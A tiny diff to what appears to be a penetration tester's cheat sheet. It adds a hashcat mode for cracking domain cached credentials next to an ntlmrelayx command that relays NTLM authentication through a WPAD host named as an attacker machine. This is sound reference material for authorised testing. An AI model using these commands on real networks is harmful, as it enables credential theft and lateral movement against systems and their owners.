@@ -1,3 +1,7 @@
+
+Domain cached credentials hashcat switch  
+hashcat -m2100
+
 **Ntlmrelayx**  
 python ntlmrelayx.py -6 -wh attacker.testsegment.local -tf targets.txt -socks -smb2support  
 
